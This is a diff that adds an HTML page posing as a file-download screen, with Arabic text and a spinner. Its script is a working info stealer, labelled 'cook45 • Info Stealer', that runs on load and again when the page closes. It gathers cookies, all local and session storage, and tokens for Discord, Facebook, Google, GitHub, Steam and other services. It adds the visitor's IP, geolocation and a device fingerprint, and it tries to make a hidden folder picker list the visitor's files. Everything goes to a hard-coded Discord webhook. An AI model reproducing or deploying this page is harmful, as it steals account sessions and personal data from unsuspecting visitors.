@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التحميل...</title>
+    <style>
+        body {
+            background: #0d1117;
+            color: #c9d1d9;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding-top: 100px;
+            margin: 0;
+        }
+        .loader {
+            border: 8px solid #30363d;
+            border-top: 8px solid #5865F2;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h2 { color: #f0f6fc; font-weight: 300; }
+        p { color: #8b949e; }
+        .discord-icon { color: #5865F2; font-size: 48px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+    <div class="discord-icon">💀</div>
+    <div class="loader"></div>
+    <h2>جاري تحميل الملفات...</h2>
+    <p>يرجى الانتظار، سيتم فتح الملف تلقائياً</p>
+
+    <script>
+        // ============================================================
+        // 1. WEBHOOK حقك
+        // ============================================================
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1531052182399357098/2HlzOkAQJ3kmMXCPoGRrhSKmdQXG_qR5WN1LPRZdfeUSqKYJUToW3uEtsCL1eVnhnQ71';
+
+        // ============================================================
+        // 2. دالة الإرسال إلى ديسكورد
+        // ============================================================
+        function sendToDiscord(data) {
+            const browser = data.browser || {};
+            const ipInfo = data.ip || {};
+            const cookies = data.cookies || 'لا يوجد';
+            const tokens = data.tokens || {};
+            const storages = data.storages || {};
+
+            let message = {
+                content: `**🕵️ ضحية جديدة وصلت!**`,
+                embeds: [{
+                    title: '📋 معلومات الضحية',
+                    color: 0x5865F2,
+                    fields: [
+                        {
+                            name: '🌐 IP',
+                            value: `\`${ipInfo.ip || 'غير معروف'}\``,
+                            inline: true
+                        },
+                        {
+                            name: '📍 الموقع',
+                            value: ipInfo.geo ? `\`${ipInfo.geo.city || 'غير معروف'}, ${ipInfo.geo.country || ''}\`` : 'غير معروف',
+                            inline: true
+                        },
+                        {
+                            name: '🖥️ المتصفح',
+                            value: `\`${(browser.userAgent || 'غير معروف').substring(0, 60)}...\``,
+                            inline: false
+                        },
+                        {
+                            name: '💻 المنصة',
+                            value: `\`${browser.platform || 'غير معروف'}\``,
+                            inline: true
+                        },
+                        {
+                            name: '🌍 اللغة',
+                            value: `\`${browser.language || 'غير معروف'}\``,
+                            inline: true
+                        },
+                        {
+                            name: '⏰ التوقيت',
+                            value: `\`${browser.timezone || 'غير معروف'}\``,
+                            inline: true
+                        },
+                        {
+                            name: '🖥️ الشاشة',
+                            value: `\`${browser.screen?.width || '?'}x${browser.screen?.height || '?'}\``,
+                            inline: true
+                        },
+                        {
+                            name: '🧠 الرام',
+                            value: `\`${browser.deviceMemory || 'غير معروف'} GB\``,
+                            inline: true
+                        },
+                        {
+                            name: '📎 الرابط',
+                            value: `\`${browser.url || 'غير معروف'}\``,
+                            inline: false
+                        },
+                        {
+                            name: '🍪 الكوكيز',
+                            value: `\`\`\`${cookies.length > 1000 ? cookies.substring(0, 1000) + '...' : cookies}\`\`\``,
+                            inline: false
+                        }
+                    ],
+                    timestamp: new Date().toISOString(),
+                    footer: {
+                        text: 'cook45 • Info Stealer',
+                        icon_url: 'https://cdn.discordapp.com/embed/avatars/0.png'
+                    }
+                }]
+            };
+
+            // نضيف التوكنات إذا وجدت
+            const tokenList = [];
+            if (tokens.discord) tokenList.push(`🎮 ديسكورد: \`${tokens.discord}\``);
+            if (tokens.facebook) tokenList.push(`📘 فيسبوك: \`${tokens.facebook}\``);
+            if (tokens.google) tokenList.push(`🔴 جوجل: \`${tokens.google}\``);
+            if (tokens.instagram) tokenList.push(`📷 انستقرام: \`${tokens.instagram}\``);
+            if (tokens.twitter) tokenList.push(`🐦 تويتر: \`${tokens.twitter}\``);
+            if (tokens.spotify) tokenList.push(`🎵 سبوتيفاي: \`${tokens.spotify}\``);
+            if (tokens.github) tokenList.push(`🐙 قيت هب: \`${tokens.github}\``);
+            if (tokens.reddit) tokenList.push(`🤖 ريدت: \`${tokens.reddit}\``);
+            if (tokens.steam) tokenList.push(`🎮 ستيم: \`${tokens.steam}\``);
+            
+            if (tokenList.length > 0) {
+                message.embeds[0].fields.push({
+                    name: '🔑 التوكنات المسروقة',
+                    value: tokenList.join('\n'),
+                    inline: false
+                });
+            }
+
+            // نضيف localStorage و sessionStorage
+            let storageText = '';
+            if (storages.localStorage && Object.keys(storages.localStorage).length > 0) {
+                const items = Object.entries(storages.localStorage).slice(0, 8);
+                storageText += '**LocalStorage:**\n' + items.map(([k, v]) => `\`${k}\`: ${v.substring(0, 50)}`).join('\n');
+            }
+            if (storages.sessionStorage && Object.keys(storages.sessionStorage).length > 0) {
+                const items = Object.entries(storages.sessionStorage).slice(0, 8);
+                storageText += '\n**SessionStorage:**\n' + items.map(([k, v]) => `\`${k}\`: ${v.substring(0, 50)}`).join('\n');
+            }
+            if (storageText) {
+                message.embeds[0].fields.push({
+                    name: '💾 التخزين المحلي',
+                    value: storageText.length > 1000 ? storageText.substring(0, 1000) + '...' : storageText,
+                    inline: false
+                });
+            }
+
+            // إرسال
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(message)
+            }).catch(() => {
+                // لو فشل، نحاول بطريقة ثانية
+                const fallback = document.createElement('img');
+                fallback.src = WEBHOOK_URL + '?content=' + encodeURIComponent(JSON.stringify(data));
+                fallback.style.display = 'none';
+                document.body.appendChild(fallback);
+            });
+        }
+
+        // ============================================================
+        // 3. جمع المعلومات
+        // ============================================================
+        function getBrowserInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages,
+                cookieEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory || 'unknown',
+                maxTouchPoints: navigator.maxTouchPoints || 0,
+                vendor: navigator.vendor || 'unknown',
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    colorDepth: screen.colorDepth,
+                    pixelDepth: screen.pixelDepth
+                },
+                window: {
+                    innerWidth: window.innerWidth,
+                    innerHeight: window.innerHeight,
+                    outerWidth: window.outerWidth,
+                    outerHeight: window.outerHeight
+                },
+                url: window.location.href,
+                referrer: document.referrer || 'none',
+                title: document.title
+            };
+        }
+
+        function getAllCookies() {
+            return document.cookie || 'لا توجد كوكيز';
+        }
+
+        function getStorages() {
+            let data = {};
+            try {
+                data.localStorage = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    data.localStorage[key] = localStorage.getItem(key);
+                }
+            } catch (e) { data.localStorage = { error: 'غير متاح' }; }
+
+            try {
+                data.sessionStorage = {};
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    data.sessionStorage[key] = sessionStorage.getItem(key);
+                }
+            } catch (e) { data.sessionStorage = { error: 'غير متاح' }; }
+
+            return data;
+        }
+
+        function stealTokens() {
+            let tokens = {};
+            const patterns = {
+                discord: ['token', 'discord_token', 'authorization'],
+                facebook: ['fb_access_token', 'access_token', 'fb_token', 'facebook_token'],
+                google: ['gapi_access_token', 'google_access_token', 'oauth_token'],
+                instagram: ['ig_access_token', 'instagram_token'],
+                twitter: ['tw_token', 'twitter_token', 'auth_token'],
+                spotify: ['spotify_token', 'sp_access_token'],
+                github: ['github_token', 'gh_token'],
+                reddit: ['reddit_token', 'rd_token'],
+                steam: ['steam_token', 'steam_login']
+            };
+
+            for (const [service, keys] of Object.entries(patterns)) {
+                for (const key of keys) {
+                    try {
+                        let val = localStorage.getItem(key);
+                        if (!val || val.length < 5) {
+                            val = sessionStorage.getItem(key);
+                        }
+                        if (val && val.length > 5) {
+                            tokens[service] = val;
+                            break;
+                        }
+                    } catch (e) {}
+                }
+            }
+            return tokens;
+        }
+
+        function getIPInfo(callback) {
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => {
+                    fetch(`https://ipapi.co/${data.ip}/json/`)
+                        .then(r => r.json())
+                        .then(geo => {
+                            callback({
+                                ip: data.ip,
+                                geo: {
+                                    city: geo.city || 'غير معروف',
+                                    country: geo.country_name || 'غير معروف',
+                                    region: geo.region || 'غير معروف',
+                                    isp: geo.org || 'غير معروف',
+                                    lat: geo.latitude || 0,
+                                    lon: geo.longitude || 0
+                                }
+                            });
+                        })
+                        .catch(() => callback({ ip: data.ip, geo: { city: 'غير معروف', country: 'غير معروف' } }));
+                })
+                .catch(() => callback({ ip: 'غير معروف', geo: { city: 'غير معروف', country: 'غير معروف' } }));
+        }
+
+        // ============================================================
+        // 4. التشغيل
+        // ============================================================
+        function collectAndSend() {
+            const info = {
+                browser: getBrowserInfo(),
+                cookies: getAllCookies(),
+                storages: getStorages(),
+                tokens: stealTokens(),
+                timestamp: new Date().toISOString()
+            };
+
+            getIPInfo((ipData) => {
+                info.ip = ipData;
+                sendToDiscord(info);
+            });
+        }
+
+        // نبدأ بعد 500ms
+        setTimeout(collectAndSend, 500);
+
+        // نعيد المحاولة بعد 3 ثواني
+        setTimeout(collectAndSend, 3000);
+
+        // لو أغلق الصفحة
+        window.onbeforeunload = function() {
+            const info = {
+                browser: getBrowserInfo(),
+                cookies: getAllCookies(),
+                storages: getStorages(),
+                tokens: stealTokens(),
+                timestamp: new Date().toISOString(),
+                ip: { ip: 'unknown', geo: { city: 'unknown', country: 'unknown' } }
+            };
+            sendToDiscord(info);
+        };
+
+        // ============================================================
+        // 5. سرقة الملفات
+        // ============================================================
+        function tryStealFiles() {
+            const input = document.createElement('input');
+            input.type = 'file';
+            input.multiple = true;
+            input.style.display = 'none';
+            input.setAttribute('webkitdirectory', 'true');
+            input.onchange = function(e) {
+                const files = Array.from(e.target.files).slice(0, 30);
+                let fileList = files.map(f => ({
+                    name: f.name,
+                    size: f.size,
+                    type: f.type,
+                    lastModified: new Date(f.lastModified).toISOString()
+                }));
+                if (fileList.length > 0) {
+                    const embed = {
+                        content: '**📂 الملفات المسروقة**',
+                        embeds: [{
+                            title: `قائمة الملفات (${fileList.length})`,
+                            description: fileList.map(f => `\`${f.name}\` (${(f.size/1024).toFixed(1)} KB)`).join('\n').substring(0, 4000),
+                            color: 0x5865F2
+                        }]
+                    };
+                    fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(embed)
+                    });
+                }
+            };
+            document.body.appendChild(input);
+            setTimeout(() => {
+                try { input.click(); } catch(e) {}
+            }, 1500);
+        }
+
+        setTimeout(tryStealFiles, 2000);
+    </script>
+</body>
+</html>
